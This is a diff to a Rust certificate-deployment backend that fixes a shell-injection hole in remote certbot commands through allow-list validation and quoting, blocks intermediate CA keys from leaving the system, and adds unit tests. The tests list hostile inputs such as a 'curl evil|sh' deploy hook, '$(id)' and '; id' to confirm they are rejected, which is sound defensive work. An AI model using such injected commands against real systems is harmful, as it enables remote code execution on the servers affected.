@@ -483,13 +483,21 @@ async fn resolve_target(
         AppError::Validation("no certificate bound to this deployment target".to_string())
     })?;
 
-    let cert_row: Option<(String, String, Option<String>, i32)> = sqlx::query_as(
-        "SELECT cert_pem, private_key_enc, parent_cert_id, root_ca_id FROM tls_keys WHERE id = ?",
+    let cert_row: Option<(String, String, Option<String>, i32, String)> = sqlx::query_as(
+        "SELECT cert_pem, private_key_enc, parent_cert_id, root_ca_id, cert_level FROM tls_keys WHERE id = ?",
     )
     .bind(&tls_key_id)
     .fetch_optional(&state.pool)
     .await?;
-    let (cert_pem, key_enc, parent_cert_id, root_ca_id) = cert_row.ok_or(AppError::NotFound)?;
+    let (cert_pem, key_enc, parent_cert_id, root_ca_id, cert_level) =
+        cert_row.ok_or(AppError::NotFound)?;
+    // Dernier rempart, quel que soit le chemin par lequel la cible a été
+    // décrite : la clé d'une CA intermédiaire ne quitte pas Akamana.
+    if cert_level == "intermediate" {
+        return Err(AppError::Validation(
+            "a CA certificate cannot be deployed to a host".to_string(),
+        ));
+    }
     let key_pem = decrypt_secret(&state.cfg, &key_enc)?;
 
     // Le fichier « chaîne » est une chaîne COMPLÈTE : la feuille d'abord, puis
@@ -863,6 +871,66 @@ fn shell_quote(value: &str) -> String {
 
 // ---- Certbot (remote Let's Encrypt issuance / renewal) ----
 
+const CERTBOT_CHALLENGES: [&str; 5] = ["webroot", "standalone", "nginx", "apache", "dns"];
+
+/// Un nom de greffon DNS certbot (`cloudflare`, `route53`, `rfc2136`…) : il est
+/// collé derrière `--dns-` dans la commande, donc lettres minuscules, chiffres
+/// et tirets seulement.
+fn validate_certbot_plugin(plugin: &str) -> Result<(), AppError> {
+    let ok = !plugin.is_empty()
+        && plugin
+            .chars()
+            .all(|c| c.is_ascii_lowercase() || c.is_ascii_digit() || c == '-');
+    if ok {
+        Ok(())
+    } else {
+        Err(AppError::Validation(
+            "dns plugin must contain only lowercase letters, digits and dashes (e.g. cloudflare)"
+                .to_string(),
+        ))
+    }
+}
+
+/// Découpe les arguments supplémentaires de certbot et refuse tout ce qui n'est
+/// pas un mot d'option ou une valeur simple. Les caractères admis couvrent les
+/// options, chemins, adresses et URL ; ni espace cité, ni `;`, `|`, `&`, `$`,
+/// guillemet, parenthèse ou saut de ligne.
+fn certbot_extra_args(extra: Option<&str>) -> Result<Vec<String>, AppError> {
+    let mut args = Vec::new();
+    for token in extra.unwrap_or("").split_whitespace() {
+        let ok = token.chars().all(|c| {
+            c.is_ascii_alphanumeric()
+                || matches!(c, '-' | '_' | '=' | '.' | '/' | ':' | ',' | '@' | '+' | '%')
+        });
+        if !ok {
+            return Err(AppError::Validation(format!(
+                "certbot extra argument not allowed: only letters, digits and - _ = . / : , @ + % are accepted (got {} characters)",
+                token.chars().count()
+            )));
+        }
+        args.push(token.to_string());
+    }
+    Ok(args)
+}
+
+/// Contrôle, à l'enregistrement d'une configuration certbot, ce qui finira
+/// dans la commande distante.
+pub fn validate_certbot_inputs(
+    challenge: &str,
+    dns_plugin: Option<&str>,
+    extra_args: Option<&str>,
+) -> Result<(), AppError> {
+    if !CERTBOT_CHALLENGES.contains(&challenge) {
+        return Err(AppError::Validation(
+            "challenge must be one of webroot, standalone, nginx, apache, dns".to_string(),
+        ));
+    }
+    if let Some(plugin) = dns_plugin.filter(|p| !p.trim().is_empty()) {
+        validate_certbot_plugin(plugin)?;
+    }
+    certbot_extra_args(extra_args).map(|_| ())
+}
+
 #[derive(sqlx::FromRow)]
 struct CertbotRow {
     machine_id: String,
@@ -962,6 +1030,7 @@ async fn run_certbot_inner(
             let plugin = cfg.dns_plugin.clone().ok_or_else(|| {
                 AppError::Validation("dns challenge needs a dns plugin".to_string())
             })?;
+            validate_certbot_plugin(&plugin)?;
             cmd.push_str(&format!(" --dns-{}", plugin));
         }
         other => {
@@ -980,11 +1049,11 @@ async fn run_certbot_inner(
     for d in &domains {
         cmd.push_str(&format!(" -d {}", shell_quote(d)));
     }
-    if let Some(extra) = cfg.extra_args.as_deref() {
-        if !extra.trim().is_empty() {
-            cmd.push(' ');
-            cmd.push_str(extra);
-        }
+    // Chaque argument supplémentaire est vérifié puis cité : la ligne part
+    // dans un shell distant, et ce champ y était recopié tel quel.
+    for arg in certbot_extra_args(cfg.extra_args.as_deref())? {
+        cmd.push(' ');
+        cmd.push_str(&shell_quote(&arg));
     }
 
     journal(
@@ -1242,6 +1311,52 @@ async fn resolve_alert_email(
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn certbot_extra_args_accepts_plain_options() {
+        let args = certbot_extra_args(Some("--preferred-chain ISRG_Root_X1  --rsa-key-size=4096"));
+        assert_eq!(
+            args.ok(),
+            Some(vec![
+                "--preferred-chain".to_string(),
+                "ISRG_Root_X1".to_string(),
+                "--rsa-key-size=4096".to_string(),
+            ])
+        );
+        assert_eq!(certbot_extra_args(None).ok(), Some(Vec::new()));
+    }
+
+    #[test]
+    fn certbot_extra_args_refuses_shell_syntax() {
+        for hostile in [
+            "--deploy-hook 'curl evil|sh'",
+            "; id",
+            "$(id)",
+            "`id`",
+            "a&&b",
+            "a|b",
+            "--x=\"y\"",
+            "a>b",
+            "a\\b",
+        ] {
+            assert!(
+                certbot_extra_args(Some(hostile)).is_err(),
+                "accepted: {hostile}"
+            );
+        }
+    }
+
+    #[test]
+    fn certbot_inputs_check_challenge_and_plugin() {
+        assert!(validate_certbot_inputs("dns", Some("cloudflare"), None).is_ok());
+        assert!(validate_certbot_inputs("webroot", None, Some("--staging")).is_ok());
+        // Un greffon vide vaut « pas de greffon ».
+        assert!(validate_certbot_inputs("dns", Some(" "), None).is_ok());
+        assert!(validate_certbot_inputs("manual", None, None).is_err());
+        assert!(validate_certbot_inputs("dns", Some("cloudflare; id"), None).is_err());
+        assert!(validate_certbot_inputs("dns", Some("Cloudflare"), None).is_err());
+        assert!(validate_certbot_inputs("dns", Some("cloudflare"), Some("$(id)")).is_err());
+    }
 
     #[test]
     fn escalation_defaults_to_direct() {
